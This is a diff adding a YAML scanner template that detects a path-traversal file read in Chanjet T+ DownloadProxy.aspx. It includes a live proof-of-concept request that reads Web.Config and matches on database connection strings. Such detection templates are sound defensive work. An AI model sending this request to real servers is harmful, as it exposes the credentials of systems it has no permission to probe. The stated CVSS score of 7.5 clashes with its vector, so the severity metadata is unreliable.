@@ -1,0 +1,57 @@
+Checked: false
+Id: 0
+VulnIde: vuln-conv2-awp-chanjet-tplus-downloadproxy-fileread
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: "/tplus/SM/DTS/DownloadProxy.aspx?preload=1&Path=../../Web.Config"
+    Headers: ''
+    PostData: ''
+    AdditionalParams: ''
+    Remark: "Path 参数未过滤，穿越读取 Web.Config"
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains
+    Content: |-
+      connectionString
+    Logic: ''
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 85
+Author: TestSecScan
+CweId: CWE-22
+CvssScore: '7.5'
+Fingerprint: 畅捷通T+
+Lang:
+  - csharp
+Tags:
+  - file-read
+TagStatus: auto
+TagSource: auto
+CvssVector: "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H"
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 用友畅捷通T+ DownloadProxy.aspx 任意文件读取漏洞
+    Description: |
+      用友畅捷通 T+ /tplus/SM/DTS/DownloadProxy.aspx 的 Path 参数未做路径校验，可穿越读取站点 Web.Config。
+      判定依据：响应包含 connectionString 数据库连接串。
+      已知边界：Web.Config 无连接串时不命中。
+    Solution: |
+      对 Path 参数做白名单校验；升级官方补丁。
+  en:
+    Name: Chanjet T+ DownloadProxy.aspx Arbitrary File Read
+    Description: |
+      The Path parameter of DownloadProxy.aspx lacks validation, allowing traversal reads of Web.Config. Detection: response contains connectionString.
+      Known limits: no hit without a connection string.
+    Solution: |
+      Whitelist the Path parameter; apply patches.
